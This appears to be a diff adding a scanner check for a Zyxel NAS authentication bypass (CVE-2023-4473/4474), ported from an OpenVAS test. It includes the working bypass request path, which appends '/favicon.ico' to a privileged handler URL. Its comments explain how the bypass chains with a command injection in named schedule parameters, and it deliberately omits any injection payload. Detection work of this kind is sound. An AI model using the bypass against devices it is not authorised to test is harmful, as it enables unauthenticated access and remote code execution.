@@ -1,0 +1,102 @@
+# Zyxel NAS326 / NAS540 / NAS542 pre-auth `/cmd,/ck6fup6/` authentication bypass
+# — CVE-2023-4473 / CVE-2023-4474 (Nov 2023 advisory)
+#
+# The NAS web server routes `/cmd,/ck6fup6/<module>/<function>` requests to the
+# privileged command handlers. Unauthenticated callers are normally redirected
+# (302) to the login page, but the authentication filter exempts any URL that
+# ends in `favicon.ico`. Appending `/favicon.ico` to a handler URL therefore
+# reaches the handler without a session (IBM X-Force, Nov 2023: "The
+# authentication bypass still works as well" on V5.21(AAZF.14)C0, the release
+# that fixed the earlier pre-auth command injection CVE-2023-27992). Chained with
+# the command injection in the same `zylog_main/configure_mail_syslog` handler it
+# gives unauthenticated RCE (CVE-2023-4473, CVSS 9.8); the Nov 2023 firmware
+# fixes the bypass together with CVE-2023-4474 (WSGI) and CVE-2023-35137/35138,
+# CVE-2023-37927/37928, which the OpenVAS NVT reports for the same check.
+#
+# Detection (port of OpenVAS `2025/zyxel/gb_nas_mult_vuln_nov23_active.nasl`,
+# OID 1.3.6.1.4.1.25623.1.0.155118, GPL-2.0-only — same URLs and patterns):
+#   1. GET /cmd,/ck6fup6/zylog_main/configure_mail_syslog            → 302 (auth enforced)
+#   2. GET /cmd,/ck6fup6/zylog_main/configure_mail_syslog/favicon.ico → 200 {"errorMsg":"OK"}
+# Step 1 is the control: the exact same handler refuses an unauthenticated
+# caller. Step 2 proves the auth filter was bypassed — the protected handler ran
+# and answered for a caller without a session. That is the real exploitation of
+# the auth-bypass primitive, done read-only.
+#
+# Why no command-injection proof (deliberate, per the "benign proof" rule):
+# the injection lives in the mail/syslog *schedule configuration* parameters
+# (schedulePeriod / scheduleHour / scheduleMinute). Any request carrying them
+# rewrites the device's syslog mail schedule — a persistent configuration change
+# on the target — and the only public confirmation is a blind time delay. So the
+# feed stops at the bypass (QoD 75) and never sends configuration parameters.
+#
+# The issue was filed under CVE-2023-27992 (first CVE of the NVT). The primitive
+# exercised here is CVE-2023-4473's bypass; CVE-2023-27992 (fixed in
+# V5.21(AAZF.14)C0) is not tested, since firmware that still answers step 2 can
+# already be past that fix.
+uid: 4a757c5f-0e70-4db5-b375-23a35c902558
+name: "Zyxel NAS /cmd,/ck6fup6/ favicon.ico Authentication Bypass (CVE-2023-4473, CVE-2023-4474)"
+description: |
+  Tests Zyxel NAS326 / NAS540 / NAS542 for the pre-authentication bypass of the
+  `/cmd,/ck6fup6/` command handlers: the authentication filter exempts URLs
+  ending in `favicon.ico`, so appending `/favicon.ico` to a handler URL reaches
+  it without a session. Chained with the command injection in the same
+  `configure_mail_syslog` handler this gives unauthenticated RCE (CVE-2023-4473).
+  The feed first confirms that the plain handler URL redirects an anonymous
+  caller (302), then that the same handler with the `/favicon.ico` suffix answers
+  200 `{"errorMsg":"OK"}`. Read-only: no configuration parameter is sent.
+cves: [CVE-2023-4473, CVE-2023-4474]
+cvss: 9.8
+severity: critical
+confidence_base: 0.30
+category: auth-bypass
+tags: [zyxel, nas, nas326, nas540, nas542, auth-bypass, pre-auth, kev, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2023-4473"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2023-4474"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2023-27992"
+  - "https://www.zyxel.com/global/en/support/security-advisories/zyxel-security-advisory-for-authentication-bypass-and-command-injection-vulnerabilities-in-nas-products"
+  - "https://www.ibm.com/think/x-force/ibm-identifies-zero-day-vulnerability-zyxel-nas-devices"
+  - "https://isc.sans.edu/diary/30884"
+
+steps:
+  # 1 — control: the handler without the suffix must enforce authentication
+  #     (302 to the login page). Anything else (200, 404, 403…) is not the
+  #     Zyxel NAS handler we are looking for — the NASL exits there too.
+  - id: control
+    action: http_request
+    method: GET
+    path: "/cmd,/ck6fup6/zylog_main/configure_mail_syslog"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: ctrl
+
+  # 2 — the bypass: same handler, `/favicon.ico` appended. Only sent when the
+  #     control showed authentication being enforced.
+  - id: bypass
+    action: http_request
+    method: GET
+    path: "/cmd,/ck6fup6/zylog_main/configure_mail_syslog/favicon.ico"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "ctrl.status == 302"
+    store_as: byp
+
+  # 3 — the handler answered an anonymous caller: auth filter bypassed.
+  - id: confirm
+    action: match
+    source: byp.body
+    pattern: "\\{\\s*\"errorMsg\"\\s*:\\s*\"OK\"\\s*\\}"
+    condition: "ctrl.status == 302 && byp.status == 200"
+    on_match:
+      finding:
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "Zyxel NAS auth bypass: GET /cmd,/ck6fup6/zylog_main/configure_mail_syslog returned {{ctrl.status}} (login enforced) but the same handler with /favicon.ico appended returned {{byp.status}} without a session: {{byp.body}}"
+      stop: true
